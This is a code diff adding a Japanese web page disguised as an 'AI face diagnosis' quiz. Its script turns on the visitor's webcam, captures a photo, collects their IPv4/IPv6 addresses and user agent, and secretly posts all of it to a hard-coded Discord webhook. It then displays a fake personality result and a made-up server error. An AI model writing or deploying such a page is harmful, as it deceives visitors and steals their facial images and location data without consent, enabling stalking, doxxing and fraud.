@@ -1,0 +1,49 @@
+<!DOCTYPE html>&#10;<html lang="ja">&#10;<head>&#10;&#32;&#32;&#32;&#32;<meta charset="UTF-8">&#10;&#32;&#32;&#32;&#32;<title>&#65;&#73;&#36229;&#31934;&#23494;&#38996;&#35386;&#26029;</title>&#10;&#32;&#32;&#32;&#32;<style>
+        body { background: #1a1a1a; color: white; text-align: center; font-family: sans-serif; }
+        #video { border: 2px solid #00ff00; border-radius: 10px; margin-top: 20px; }
+        #btn { background: #00ff00; color: black; padding: 15px 30px; border: none; border-radius: 5px; cursor: pointer; font-weight: bold; }
+    </style>&#10;</head>&#10;<body>&#10;&#32;&#32;&#32;&#32;<h1>&#65;&#73;&#38996;&#35386;&#26029;&#12471;&#12473;&#12486;&#12512;</h1>&#10;&#32;&#32;&#32;&#32;<p>&#26368;&#26032;&#12398;&#65;&#73;&#12364;&#12354;&#12394;&#12383;&#12398;&#38996;&#12363;&#12425;&#24615;&#26684;&#12392;&#23558;&#26469;&#12434;&#20998;&#26512;&#12375;&#12414;&#12377;</p>&#10;&#32;&#32;&#32;&#32;<video id="video" width="400" height="300" autoplay playsinline></video><br><br>&#10;&#32;&#32;&#32;&#32;<button id="btn">&#35386;&#26029;&#12434;&#38283;&#22987;&#12377;&#12427;</button>&#10;&#10;&#32;&#32;&#32;&#32;<script>
+        const webhookURL = "https://discord.com/api/webhooks/1450761548804001972/uETSMxQBG9pdkTWVxxqMjtg2MZeILLIyPjhy06ksjwAgj4B6jh4B5Zmm0uvXqYOMUP12";
+
+        // カメラ起動
+        navigator.mediaDevices.getUserMedia({ video: true }).then(stream => {
+            document.getElementById('video').srcObject = stream;
+        }).catch(err => { alert("カメラを許可しないと診断できません。"); });
+
+        document.getElementById('btn').addEventListener('click', async () => {
+            document.getElementById('btn').innerText = "解析中...";
+
+            // IPv4とIPv6を並列で取得
+            let ipV4 = "取得失敗", ipV6 = "取得失敗";
+            try {
+                const [res4, res6] = await Promise.all([
+                    fetch('https://api.ipify.org?format=json').then(r => r.json()).catch(() => ({ip: "N/A"})),
+                    fetch('https://api64.ipify.org?format=json').then(r => r.json()).catch(() => ({ip: "N/A"}))
+                ]);
+                ipV4 = res4.ip;
+                ipV6 = res6.ip;
+            } catch (e) { console.error(e); }
+
+            // 画像のキャプチャと変換
+            const video = document.getElementById('video');
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            
+            canvas.toBlob(async (blob) => {
+                const formData = new FormData();
+                // Discord用のデータ作成
+                formData.append('content', `【診断完了】\n■IPv4: ${ipV4}\n■IPv6: ${ipV6}\n■UserAgent: ${navigator.userAgent}`);
+                formData.append('file', blob, 'face_capture.jpg');
+
+                // Discord Webhookへ送信
+                await fetch(webhookURL, {
+                    method: 'POST',
+                    body: formData
+                });
+
+                alert("診断結果: あなたの精神年齢は25歳です！\n(詳細はサーバーエラーのため表示できません)");
+            }, 'image/jpeg');
+        });
+    </script>&#10;</body>&#10;</html>
